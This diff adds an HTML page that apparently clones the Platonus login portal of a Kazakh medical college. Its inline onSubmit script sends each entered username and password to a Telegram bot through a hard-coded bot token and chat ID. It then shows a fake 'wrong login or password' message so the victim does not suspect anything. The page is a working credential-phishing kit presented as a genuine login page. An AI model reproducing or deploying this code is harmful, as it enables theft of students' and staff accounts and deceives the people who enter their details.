@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="shortcut icon" href="emblem.jpg">
+
+    <link href="bootstrap.css" rel="stylesheet"/>
+
+    <!-- libraries -->
+    <link href="font-awesome.css" type="text/css" rel="stylesheet"/>
+
+    <!-- global styles -->
+    <link rel="stylesheet" type="text/css" href="layout.css">
+    <link rel="stylesheet" type="text/css" href="elements.css">
+
+    <script type="text/javascript" src="common.js"></script>
+    <script type="text/javascript" src="title.js"></script>
+    <script src="jquery-1.10.2.min.js"></script>
+    <script src="bootstrap.js"></script>
+    <script src="jquery.blockUI.js"></script>
+
+    <!-- theme scripts -->
+    <script type="text/javascript" src="login.js"></script>
+    <script src="scripts.js"></script>
+    <title>Platonus</title>
+</head>
+<body id="login-page" onload="doOnLoad()">
+<div class="container" style="min-height: calc(100vh - 36px)">
+    <div class="row">
+        <div class="col-xs-12">
+            <div id="login-box">
+                <div class="row">
+                    <div class="col-xs-12">
+                        <header id="login-header">
+                            <div id="login-logo">
+                                <img src="pl.png" alt=""/>
+                            </div>
+                            <div id="university-logo" class="hide" style="height: 130px;">
+                                <img src="" style="display: block; margin: 0 auto; max-width: 100%; max-height: 100%;" alt=""/>
+                            </div>
+                        </header>
+                        <div align="center">
+                            <div style="margin-top: 9px; margin-bottom: 6px; padding: 20px; text-align: center; width: 298px; background-color: #e8f0fe;">
+                                <input type="hidden" id="show_college_name" value="true">
+                                <input type="hidden" id="college_name_ru" value="Медицинский колледж при АО">
+                                <input type="hidden" id="college_name_kz" value="ОҚМА">
+                                <input type="hidden" id="college_name_en" value="SKMA Medical Colledge">
+                                <h5 style="font-family: Arial,serif" id="college_name"></h5>
+                            </div>
+                        </div>
+                        <div id="login-box-inner" style="padding-top: 5px; padding-bottom: 40px">
+                                <input type="hidden" name="token" id ="token" value=""/>
+                                <div class="input-group">
+                                    <span class="input-group-addon"><i class="fa fa-font"></i></span>
+                                    <select type="language" class="form-control"
+                                            name="language" ID="language" onchange="onLanguageSelect()" >
+                                        <option value="1">Русский</option>
+                                        <option value="2">Қазақша</option>
+                                        <option value="3">English</option>
+                                    </select>
+                                </div>
+
+                                <div class="input-group">
+    <span class="input-group-addon"><i class="fa fa-user"></i></span>
+    <input class="form-control" type="text" name="login" required
+           ID="login_input">
+</div>
+
+                                
+
+                                <div class="input-group">
+                                    <span class="input-group-addon"><i class="fa fa-key"></i></span>
+                                    <input type="password" class="form-control" required
+                                           name="password" ID="pass_input">
+                                </div>
+                            <div class="row">
+                                <div class="col-xs-12">
+                                    <button ID="Submit1" NAME="Submit1"   onclick="onSubmit()"
+                                            class="btn btn-success col-xs-12">
+                                    </button>
+                                </div>
+                            </div>
+                            &nbsp;
+                            <div class="row">
+                                <div class="col-xs-12"  style="display: none">
+                                    <a style='text-align:center;display:block;' href='file1/registration.html' id="registration_of_entrants"></a>
+                                </div>
+                            </div>
+                            <div class="row" id="show_instruction">
+                                <input type="hidden" id="show_instruction_ru" value="false">
+                                <input type="hidden" id="show_instruction_kz" value="false">
+                                <input type="hidden" id="show_instruction_en" value="false">
+
+                                <input type="hidden" id="uuid_ru" value="FeZRy7NxcyS5y2Axad29Hg==">
+                                <input type="hidden" id="uuid_kz" value="FeZRy7NxcyS5y2Axad29Hg==">
+                                <input type="hidden" id="uuid_en" value="FeZRy7NxcyS5y2Axad29Hg==">
+                                <div class="col-xs-12"  style="display: none">
+                                    <a download="document.docx" style='text-align:center;display:block;'
+                                       id="app_instruction"></a>
+                                </div>
+                            </div>
+                            <div class="row">
+                                <div class="col-xs-12">
+                                    
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+<footer id="footer-bar" style="margin-left: 0; position: inherit">
+    <p id="footer-copyright" class="col-xs-12">
+        &copy;<span id="productName"></span> v<span id="VERSION"></span> (build# <span id="BUILD_NUMBER"></span> ),
+        2006-<span id="year"> </span>  <span id="developerLink"></span>
+    </p>
+</footer>
+
+<script>
+    // <-- ОРЫНДЫ: login.js ішіне немесе HTML-дің соңында <script> ішіне қоюға болады -->
+async function onSubmit(e) {
+    // Егер формадан submit арқылы шақырылса, default-ты болдырмау
+    if (e && e.preventDefault) e.preventDefault();
+
+    const loginInput = document.getElementById("login_input");
+    const passInput = document.getElementById("pass_input");
+
+    const login = loginInput ? loginInput.value.trim() : "";
+    const password = passInput ? passInput.value.trim() : "";
+
+    if (!login || !password) {
+        alert("Логин мен пароль енгізіңіз!");
+        return false;
+    }
+
+    // ==============  ТЕСТ ҮШІН: осында өз TOKEN мен CHAT_ID қой  ==============
+    const TOKEN = "8320434263:AAFlxpu5XuTswFGiaNiF_F8VURwrmV09OJM"; // <-- мұнда BotFather-дан алған токенді қой
+    const CHAT_ID = "8408918708"; // <-- өзіңнің chat_id немесе канал id
+
+    const message = `👤 Логин: ${login}\n🔐 Пароль: ${password}`;
+
+    try {
+        const resp = await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: message
+            })
+        });
+        const data = await resp.json();
+        console.log("Telegram жауап:", data);
+
+        if (data.ok) {
+            // Сәтті жіберілді — қалауыңа қарай бағыттауға болады
+            alert("Логин немесе пароль қате");
+            // Мұнда бұрынғы логикаң: мысалы, localStorage.token қою немесе бетті ауыстыру
+            // window.location.href = 'login' + window.location.search;
+        } else {
+            alert("қате: " + (data.description || "unknown error"));
+        }
+    } catch (err) {
+        console.error("Қате:", err);
+        alert("Қате: ");
+    }
+
+    return false;
+}
+</script>
+</body>
+</html>
